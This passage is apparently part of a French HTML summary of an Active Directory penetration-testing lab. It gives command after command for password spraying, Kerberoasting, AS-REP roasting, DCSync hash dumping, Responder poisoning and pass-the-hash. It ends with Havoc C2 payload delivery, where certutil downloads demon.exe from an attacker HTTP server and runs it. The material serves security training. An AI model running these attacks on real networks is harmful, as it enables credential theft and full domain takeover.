+<h2 id="19-password-spray-via-smb">19. Password Spray via SMB</h2>
+<span id="cmd-1579"></span><div>CMD-1579 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>crackmapexec<span> </span>smb<span> </span><span>$ip</span><span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$usersfile</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span>
+</code></pre></section><p>Le screenshot montre des statuts de type :</p>
+<span id="cmd-1580"></span><div>CMD-1580 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>STATUS_LOGON_FAILURE
+Pwn3d!
+</code></pre></section><p><code>Pwn3d!</code> indique qu’un compte possède des privilèges élevés suffisants dans le contexte CrackMapExec.</p>
+<hr/>
+<h2 id="20-password-spray-via-winrm">20. Password Spray via WinRM</h2>
+<span id="cmd-1581"></span><div>CMD-1581 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>crackmapexec<span> </span>winrm<span> </span><span>$ip</span><span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$usersfile</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span>
+</code></pre></section><p>Cette méthode permet d’identifier les comptes pouvant s’authentifier sur WinRM.</p>
+<hr/>
+<h2 id="21-kerberoast-attack">21. Kerberoast Attack</h2>
+<p>Le document demande un TGS pour un compte de service avec SPN.</p>
+<span id="cmd-1582"></span><div>CMD-1582 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./GetUserSPNs.py<span> </span><span>\</span>
+-request<span> </span><span>\</span>
+<span>"</span><span>$domain</span><span>/</span><span>$user</span><span>:</span><span>$password</span><span>"</span>
+</code></pre></section><p>Résultat attendu : récupération d’un ticket Kerberos exploitable hors ligne.</p>
+<hr/>
+<h2 id="22-cracking-du-ticket-kerberoast">22. Cracking du ticket Kerberoast</h2>
+<p>Hashcat :</p>
+<span id="cmd-1583"></span><div>CMD-1583 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>hashcat<span> </span>-a<span> </span><span>0</span><span> </span>-m<span> </span><span>13100</span><span> </span><span>\</span>
+<span>"</span><span>$tgsfile</span><span>"</span><span> </span><span>\</span>
+<span>"</span><span>$wordlist</span><span>"</span><span> </span><span>\</span>
+--force
+</code></pre></section><table>
+<thead>
+<tr>
+<th>Option</th>
+<th>Rôle</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>-a 0</code></td>
+<td>Dictionary attack</td>
+</tr>
+<tr>
+<td><code>-m 13100</code></td>
+<td>Kerberos TGS-REP etype 23</td>
+</tr>
+<tr>
+<td><code>kerbticket.txt</code></td>
+<td>Hash/ticket</td>
+</tr>
+<tr>
+<td><code>PasswordList.txt</code></td>
+<td>Wordlist</td>
+</tr>
+<tr>
+<td><code>--force</code></td>
+<td>Forcer l’exécution</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 id="23-as-reproast-attack">23. AS-REProast Attack</h2>
+<p>Commande :</p>
+<span id="cmd-1584"></span><div>CMD-1584 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./GetNPUsers.py<span> </span>-request<span> </span><span>"</span><span>$domain</span><span>/"</span>
+</code></pre></section><p>Le document montre un compte vulnérable dont un hash AS-REP est renvoyé.</p>
+<hr/>
+<h2 id="24-cracking-as-rep-avec-john">24. Cracking AS-REP avec John</h2>
+<span id="cmd-1585"></span><div>CMD-1585 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>john<span> </span><span>"</span><span>$asrepfile</span><span>"</span><span> </span><span>\</span>
+--wordlist<span>=</span><span>"</span><span>$wordlist</span><span>"</span>
+</code></pre></section><p>Le document utilise John the Ripper pour casser le secret associé.</p>
+<hr/>
+<h2 id="25-initial-access-evil-winrm-py">25. Initial Access — Evil-WinRM-Py</h2><blockquote><p>Client Python choisi : evil-winrm-py remplace le client Ruby de cet exemple. Les options -i, -u et -p sont conservées, mais -n devient --no-colors. Vérifier <code>evil-winrm-py --help</code> pour votre version. <a>Guide officiel du client Python</a>.</p></blockquote>
+<p>Avec credentials récupérés :</p>
+<span id="cmd-1586"></span><div>CMD-1586 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>evil-winrm-py<span> </span><span>\</span>
+-i<span> </span><span>"</span><span>$ip</span><span>"</span><span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$user</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+--no-colors
+</code></pre></section><p>Objectif :</p>
+<table>
+<thead>
+<tr>
+<th>Élément</th>
+<th>Détail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Protocole</td>
+<td>WinRM</td>
+</tr>
+<tr>
+<td>Machine</td>
+<td>Domain Controller</td>
+</tr>
+<tr>
+<td>Auth</td>
+<td>Username/password</td>
+</tr>
+<tr>
+<td>Résultat</td>
+<td>Shell PowerShell distant</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 id="26-initial-access-metasploit-psexec">26. Initial Access — Metasploit PsExec</h2><blockquote><p>Bloc conservé comme exemple historique. msfconsole ne développe pas les variables Bash : les valeurs restent écrites explicitement.</p></blockquote>
+<p>Lancement :</p>
+<span id="cmd-1587"></span><div>CMD-1587 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>msfconsole
+</code></pre></section><p>Module :</p>
+<span id="cmd-1588"></span><div>CMD-1588 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>use exploit/windows/smb/psexec
+</code></pre></section><p>Configuration :</p>
+<span id="cmd-1589"></span><div>CMD-1589 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>set RHOST 192.168.192.142
+set SMBUser user1
+set SMBPass Password@123
+exploit
+</code></pre></section><p>Le screenshot montre l’obtention d’une session Meterpreter.</p>
+<hr/>
+<div>LDAP authentifié et BloodHound</div><h2 id="27-bloodhound-and-authenticated-enumeration">27. BloodHound and Authenticated Enumeration</h2>
+<p>Une fois des credentials valides obtenus, le document effectue une <strong>nouvelle phase d’énumération authentifiée</strong>.</p>
+<p>Point clé :</p>
+<blockquote>
+<p>Certaines informations ne sont visibles qu’après authentification et n’étaient pas disponibles pendant l’énumération anonyme.</p>
+</blockquote>
+<hr/>
+<h2 id="28-authenticated-ldap-enumeration-computers">28. Authenticated LDAP Enumeration — Computers</h2>
+<span id="cmd-1590"></span><div>CMD-1590 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$user</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+-d<span> </span><span>"</span><span>$domain</span><span>"</span><span> </span><span>\</span>
+-C
+</code></pre></section><p>But : énumérer les objets ordinateur.</p>
+<p>Le screenshot montre des systèmes de type :</p>
+<span id="cmd-1591"></span><div>CMD-1591 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>DC
+PC1
+PC2
+</code></pre></section><p>avec leurs versions Windows.</p>
+<hr/>
+<h2 id="29-unconstrained-delegation">29. Unconstrained Delegation</h2>
+<p>Commande :</p>
+<span id="cmd-1592"></span><div>CMD-1592 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>windapsearch.py<span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$user</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+-d<span> </span><span>"</span><span>$domain</span><span>"</span><span> </span><span>\</span>
+--unconstrained-computer
+</code></pre></section><p>But : identifier les machines configurées avec <strong>unconstrained delegation</strong>.</p>
+<p>Le document montre plusieurs objets ordinateurs retournés.</p>
+<hr/>
+<h2 id="30-bloodhound-depuis-kali">30. BloodHound depuis Kali</h2>
+<p>Collecte :</p>
+<span id="cmd-1593"></span><div>CMD-1593 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>bloodhound-python<span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$user</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+-c<span> </span>All<span> </span><span>\</span>
+-dc<span> </span><span>"</span><span>$dchost</span><span>"</span><span> </span><span>\</span>
+-d<span> </span><span>"</span><span>$domain</span><span>"</span><span> </span><span>\</span>
+-ns<span> </span><span>"</span><span>$ip</span><span>"</span>
+</code></pre></section><blockquote>
+<p><strong>Note :</strong> le PDF utilise <code>thecyborg.lb</code> dans cette commande alors que le domaine est présenté ailleurs comme <code>thecyborg.lab</code>. Cette différence est conservée car elle apparaît dans la source.</p>
+</blockquote>
+<p>Lancement Neo4j :</p>
+<span id="cmd-1594"></span><div>CMD-1594 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>neo4j<span> </span>console
+</code></pre></section><p>Lancement BloodHound :</p>
+<p><em>Bloc technique identique fusionné : <span>voir CMD-1550 (référence historique hors fiche)</span>.</em></p>
+<hr/>
+<h2 id="31-bloodhound-informations-collectees">31. BloodHound — informations collectées</h2>
+<p>Le screenshot montre la collecte de catégories comme :</p>
+<span id="cmd-1595"></span><div>CMD-1595 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>users
+groups
+computers
+domains
+GPOs
+containers
+sessions
+local groups
+ACLs
+object properties
+</code></pre></section><p>Le <strong>graphe de la page 17 du PDF</strong> visualise les relations entre utilisateurs, groupes, machines et le domaine.</p>
+<p>Objectif :</p>
+<span id="cmd-1596"></span><div>CMD-1596 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>AD objects
+   ↓
+relationships
+   ↓
+attack paths
+   ↓
+privilege escalation / lateral movement
+</code></pre></section><hr/>
+<div>DCSync, Responder et identifiants</div><h2 id="32-credential-harvest">32. Credential Harvest</h2>
+<p>Le document décrit deux grandes méthodes :</p>
+<table>
+<thead>
+<tr>
+<th>Technique</th>
+<th>But</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>DCSync</td>
+<td>Extraire les hashes du domaine</td>
+</tr>
+<tr>
+<td>Responder</td>
+<td>Capturer des authentifications NTLMv2</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 id="33-dcsync-attack">33. DCSync Attack</h2>
+<p>Avant DCSync, le document vérifie l’appartenance à <code>Domain Admins</code>.</p>
+<span id="cmd-1597"></span><div>CMD-1597 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python3<span> </span>./windapsearch.py<span> </span><span>\</span>
+-d<span> </span><span>"</span><span>$domain</span><span>"</span><span> </span><span>\</span>
+-u<span> </span><span>"</span><span>$user</span><span>"</span><span> </span><span>\</span>
+-p<span> </span><span>"</span><span>$password</span><span>"</span><span> </span><span>\</span>
+-m<span> </span><span>'Domain Admins'</span>
+</code></pre></section><p>Le lab montre <code>user1</code> membre d’un groupe privilégié.</p>
+<hr/>
+<h2 id="34-dump-des-hashes-avec-impacket">34. Dump des hashes avec Impacket</h2>
+<p>Commande écrite dans le PDF :</p>
+<span id="cmd-1598"></span><div>CMD-1598 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>impacket-secretsdump<span> </span><span>\</span>
+<span>"</span><span>$domain</span><span>/</span><span>$user</span><span>:</span><span>$password</span><span>@</span><span>$ip</span><span>"</span>
+</code></pre></section><blockquote>
+<p><strong>Note :</strong> le script Impacket est généralement nommé <code>secretsdump.py</code>, mais le PDF affiche <code>secretdump.py</code>. Ce résumé conserve la forme de la source.</p>
+</blockquote>
+<p>Résultat recherché :</p>
+<span id="cmd-1599"></span><div>CMD-1599 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>Domain users
+Administrator
+krbtgt
+NTLM hashes
+</code></pre></section><p>Le document explique que ces hashes peuvent ensuite servir pour :</p>
+<span id="cmd-1600"></span><div>CMD-1600 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>Pass-the-Hash
+Golden/Silver ticket scenarios
+Lateral movement
+Domain dominance
+</code></pre></section><hr/>
+<h2 id="35-responder">35. Responder</h2>
+<p>Commande :</p>
+<span id="cmd-1601"></span><div>CMD-1601 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>responder<span> </span>-I<span> </span><span>"</span><span>$iface</span><span>"</span><span> </span>--wpad<span> </span>-v
+</code></pre></section><p>Le PDF décrit Responder comme un outil de poisoning :</p>
+<span id="cmd-1602"></span><div>CMD-1602 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>LLMNR
+NBT-NS
+MDNS
+</code></pre></section><p>avec des serveurs d’authentification rogue :</p>
+<span id="cmd-1603"></span><div>CMD-1603 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>HTTP
+SMB
+MSSQL
+FTP
+LDAP
+</code></pre></section><p>et support d’authentification :</p>
+<span id="cmd-1604"></span><div>CMD-1604 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>NTLMv1
+NTLMv2
+LMv2
+NTLMSSP
+Basic HTTP
+</code></pre></section><hr/>
+<h2 id="36-scenario-responder-http">36. Scénario Responder HTTP</h2>
+<p>Le document montre un utilisateur qui accède à un nom invalide :</p>
+<span id="cmd-1605"></span><div>CMD-1605 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>http://thecyborglab/
+</code></pre></section><p>Responder répond alors à la requête et provoque une tentative d’authentification.</p>
+<p>Résultat :</p>
+<span id="cmd-1606"></span><div>CMD-1606 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>NTLMv2 hash de user1
+</code></pre></section><hr/>
+<h2 id="37-cracking-ntlmv2">37. Cracking NTLMv2</h2>
+<span id="cmd-1607"></span><div>CMD-1607 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>john<span> </span><span>"</span><span>$ntlmfile</span><span>"</span><span> </span><span>\</span>
+--wordlist<span>=</span>./PasswordList.txt
+</code></pre></section><p>Le document montre ensuite un autre exemple via SMB.</p>
+<hr/>
+<h2 id="38-scenario-responder-smb">38. Scénario Responder SMB</h2>
+<p>Depuis une machine Windows :</p>
+<span id="cmd-1608"></span><div>CMD-1608 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>\\thecyborglab
+</code></pre></section><p>Responder capture alors un hash NTLMv2.</p>
+<p>Le screenshot montre un exemple avec le compte :</p>
+<p><em>Bloc technique identique fusionné : <span>voir CMD-0938 (référence historique hors fiche)</span>.</em></p>
+<p>Cracking :</p>
+<span id="cmd-1609"></span><div>CMD-1609 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>john<span> </span>ntlmhash.txt<span> </span><span>\</span>
+--wordlist<span>=</span>./PasswordList.txt
+</code></pre></section><hr/>
+<div>Mouvement latéral</div><h2 id="39-lateral-movement">39. Lateral Movement</h2>
+<p>Le document explique que le mouvement latéral devient possible une fois des <strong>credentials ou hashes valides</strong> obtenus.</p>
+<p>Il mentionne une mauvaise pratique fréquente :</p>
+<blockquote>
+<p>réutiliser le même mot de passe local Administrator sur plusieurs workstations lorsqu’une solution de type LAPS n’est pas déployée.</p>
+</blockquote>
+<hr/>
+<h2 id="40-pass-the-hash-attack">40. Pass-The-Hash Attack</h2>
+<p>Accès à une workstation :</p>
+<span id="cmd-1610"></span><div>CMD-1610 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./psexec.py<span> </span><span>\</span>
+<span>"</span><span>$domain</span><span>/administrator@</span><span>$pc1</span><span>"</span><span> </span><span>\</span>
+-hashes<span> </span><span>"</span><span>$hashes</span><span>"</span>
+</code></pre></section><p>Concept :</p>
+<span id="cmd-1611"></span><div>CMD-1611 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>NTLM hash
+   ↓
+Authentication
+   ↓
+Remote execution
+   ↓
+No clear-text password required
+</code></pre></section><hr/>
+<h2 id="41-pth-contre-le-domain-controller">41. PTH contre le Domain Controller</h2>
+<span id="cmd-1612"></span><div>CMD-1612 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./psexec.py<span> </span><span>\</span>
+<span>"</span><span>$domain</span><span>/administrator@</span><span>$ip</span><span>"</span><span> </span><span>\</span>
+-hashes<span> </span><span>"</span><span>$hashes</span><span>"</span>
+</code></pre></section><p>Le screenshot montre l’accès distant au DC avec le hash Administrator.</p>
+<hr/>
+<h2 id="42-powershell-remoting">42. PowerShell Remoting</h2>
+<p>Une fois sur le DC via PsExec, le document ouvre PowerShell :</p>
+<span id="cmd-1613"></span><div>CMD-1613 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>powershell
+</code></pre></section><p>Puis utilise :</p>
+<span id="cmd-1614"></span><div>CMD-1614 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>powershell</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code><span>Enter-PSSession</span> <span>-ComputerName</span> <span>PC1</span><span>.</span><span>thecyborg</span><span>.</span><span>lab</span>
+</code></pre></section><p>Pour PC2 :</p>
+<span id="cmd-1615"></span><div>CMD-1615 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>powershell</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code><span>Enter-PSSession</span> <span>-ComputerName</span> <span>PC2</span><span>.</span><span>thecyborg</span><span>.</span><span>lab</span>
+</code></pre></section><p>Objectif :</p>
+<span id="cmd-1616"></span><div>CMD-1616 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>DC
+ ├── PC1
+ └── PC2
+</code></pre></section><p>Le mouvement latéral se fait ici à partir d’un contexte privilégié.</p>
+<hr/>
+<div>Havoc et C2</div><h2 id="43-havoc-c2-framework">43. Havoc C2 Framework</h2>
+<p>Le document utilise Havoc comme exemple de Command &amp; Control open source.</p>
+<p>Il compare conceptuellement C2 à des frameworks comme :</p>
+<span id="cmd-1617"></span><div>CMD-1617 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>Cobalt Strike
+Brute Ratel
+Havoc
+</code></pre></section><p>mais choisit Havoc pour la démonstration.</p>
+<hr/>
+<h2 id="44-configuration-havoc">44. Configuration Havoc</h2>
+<p>Modifier le profil :</p>
+<span id="cmd-1618"></span><div>CMD-1618 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>nano<span> </span>/usr/share/havoc/profiles/havoc.yaotl
+</code></pre></section><p>Lancer le serveur :</p>
+<span id="cmd-1619"></span><div>CMD-1619 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>havoc<span> </span>server<span> </span>--profile<span> </span>/user/share/havoc/profiles/havoc.yaotl
+</code></pre></section><blockquote>
+<p>Le PDF affiche <code>/user/share/...</code> dans la commande serveur, alors que le fichier de configuration montré se trouve sous <code>/usr/share/...</code>. Cette incohérence est conservée comme dans la source.</p>
+</blockquote>
+<hr/>
+<h2 id="45-client-havoc">45. Client Havoc</h2>
+<span id="cmd-1620"></span><div>CMD-1620 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>havoc<span> </span>client
+</code></pre></section><p>Dans l’interface :</p>
+<span id="cmd-1621"></span><div>CMD-1621 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>View
+  ↓
+Listener
+  ↓
+Add
+</code></pre></section><p>Le screenshot montre un listener HTTP configuré depuis le client.</p>
+<hr/>
+<h2 id="46-generation-du-payload-havoc">46. Génération du payload Havoc</h2>
+<p>Dans l’interface :</p>
+<span id="cmd-1622"></span><div>CMD-1622 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>Attack
+  ↓
+Payload
+  ↓
+Generate
+</code></pre></section><p>Le document montre un payload de type <strong>Demon</strong>, architecture x64, format Windows EXE.</p>
+<hr/>
+<h2 id="47-hebergement-du-payload">47. Hébergement du payload</h2>
+<p>Sur Kali :</p>
+<span id="cmd-1623"></span><div>CMD-1623 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>python<span> </span>-m<span> </span>http.server<span> </span><span>9090</span>
+</code></pre></section><hr/>
+<h2 id="48-delivery-du-payload-depuis-une-session-pth">48. Delivery du payload depuis une session PTH</h2><blockquote><p>Sur la cible Windows, CMD ne sait pas interpréter les variables Bash ; l’adresse du serveur HTTP reste celle de l’exemple d’origine.</p></blockquote>
+<p>Accès PTH :</p>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1612) :</strong></p>
+<section><div><div><i></i><i></i><i></i></div><span>bash</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>./psexec.py<span> </span><span>\</span>
+<span>"</span><span>$domain</span><span>/administrator@</span><span>$ip</span><span>"</span><span> </span><span>\</span>
+-hashes<span> </span><span>"</span><span>$hashes</span><span>"</span>
+</code></pre></section><p>Download du payload :</p>
+<span id="cmd-1624"></span><div>CMD-1624 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>cmd</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>certutil.exe -urlcache -f \
+http://192.168.192.128:9090/demon.x64.exe \
+demon.exe
+</code></pre></section><p>Exécution :</p>
+<span id="cmd-1625"></span><div>CMD-1625 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>cmd</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>demon.exe
+</code></pre></section><p>Résultat :</p>
+<span id="cmd-1626"></span><div>CMD-1626 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>Native shell / PTH
+   ↓
+Download C2 payload
+   ↓
+Execute
+   ↓
+Havoc session
+</code></pre></section><hr/>
+<h2 id="49-replication-vers-pc1-et-pc2">49. Réplication vers PC1 et PC2</h2>
+<p>La page 27 montre visuellement plusieurs sessions Havoc actives simultanément :</p>
+<span id="cmd-1627"></span><div>CMD-1627 · SRC-008</div>
+<section><div><div><i></i><i></i><i></i></div><span>text</span><button><svg><rect></rect><path></path></svg><span>Copier</span></button></div><pre><code>Domain Controller
+PC1
+PC2
+</code></pre></section><p>Le but est de centraliser le contrôle des machines compromises depuis le C2.</p>
+<hr/>
+<div>Synthèse et annexes de référence</div><h2 id="50-tableau-synthetique-des-attaques">50. Tableau synthétique des attaques</h2>
+<table>
+<thead>
+<tr>
+<th>Technique</th>
+<th>Condition</th>
+<th>Outil</th>
+<th>Résultat</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>LDAP anonymous enum</td>
+<td>LDAP permissif</td>
+<td>windapsearch</td>
+<td>Users/groups/SPN</td>
+</tr>
+<tr>
+<td>SMB anonymous</td>
+<td>Share ouvert</td>
+<td>smbclient</td>
+<td>Fichiers</td>
+</tr>
+<tr>
+<td>Password spray</td>
+<td>User list + password probable</td>
+<td>kerbrute/CME</td>
+<td>Credentials valides</td>
+</tr>
+<tr>
+<td>Kerberoasting</td>
+<td>SPN + user auth</td>
+<td>GetUserSPNs</td>
+<td>TGS crackable</td>
+</tr>
+<tr>
+<td>AS-REP Roasting</td>
+<td>Preauth disabled</td>
+<td>GetNPUsers</td>
+<td>AS-REP crackable</td>
+</tr>
+<tr>
+<td>WinRM access</td>
+<td>Credentials valides</td>
+<td>Evil-WinRM-Py</td>
+<td>Shell</td>
+</tr>
+<tr>
+<td>PsExec</td>
+<td>SMB + privilèges</td>
+<td>Metasploit/Impacket</td>
+<td>Remote command</td>
+</tr>
+<tr>
+<td>BloodHound</td>
+<td>Credentials AD</td>
+<td>bloodhound-python</td>
+<td>Attack paths</td>
+</tr>
+<tr>
+<td>DCSync</td>
+<td>Droit de réplication/priv élevé</td>
+<td>secretsdump</td>
+<td>NTLM domain hashes</td>
+</tr>
+<tr>
+<td>Responder</td>
+<td>LLMNR/NBT-NS/mDNS vulnérable</td>
+<td>Responder</td>
+<td>NTLMv2</td>
+</tr>
+<tr>
+<td>PTH</td>
+<td>NTLM valide</td>
+<td>psexec</td>
+<td>Accès sans mot de passe clair</td>
+</tr>
+<tr>
+<td>PowerShell Remoting</td>
+<td>WinRM / droits</td>
+<td>Enter-PSSession</td>
+<td>Lateral movement</td>
+</tr>
+<tr>
+<td>Havoc C2</td>
+<td>Payload exécuté</td>
+<td>Havoc</td>
+<td>C2 session</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 id="51-ports-importants-dans-le-scenario-ad">51. Ports importants dans le scénario AD</h2>
+<table>
+<thead>
+<tr>
+<th>Port</th>
+<th>Service</th>
+<th>Rôle</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>53</td>
+<td>DNS</td>
+<td>Résolution domaine</td>
+</tr>
+<tr>
+<td>88</td>
+<td>Kerberos</td>
+<td>Authentification / spraying</td>
+</tr>
+<tr>
+<td>135</td>
+<td>RPC</td>
+<td>Windows RPC</td>
+</tr>
+<tr>
+<td>139</td>
+<td>NetBIOS</td>
+<td>SMB legacy</td>
+</tr>
+<tr>
+<td>389</td>
+<td>LDAP</td>
+<td>Directory service</td>
+</tr>
+<tr>
+<td>445</td>
+<td>SMB</td>
+<td>Shares / auth / PsExec</td>
+</tr>
+<tr>
+<td>464</td>
+<td>Kerberos kpasswd</td>
+<td>Changement password</td>
+</tr>
+<tr>
+<td>593</td>
+<td>RPC over HTTP</td>
+<td>RPC</td>
+</tr>
+<tr>
+<td>636</td>
+<td>LDAPS</td>
+<td>LDAP SSL</td>
+</tr>
+<tr>
+<td>3268</td>
+<td>Global Catalog</td>
+<td>LDAP GC</td>
+</tr>
+<tr>
+<td>3269</td>
+<td>Global Catalog SSL</td>
+<td>LDAPS GC</td>
+</tr>
+<tr>
+<td>3389</td>
+<td>RDP</td>
+<td>Remote Desktop</td>
+</tr>
+<tr>
+<td>5985</td>
+<td>WinRM</td>
+<td>PowerShell Remoting</td>
+</tr>
+<tr>
+<td>9389</td>
+<td>ADWS</td>
+<td>Active Directory Web Services</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 id="52-commandes-cles-cheat-sheet">52. Commandes clés — cheat sheet</h2>
+<h3 id="reseau">Réseau</h3>
+<span id="cmd-1628"></span><div>CMD-1628 · SRC-008</div>
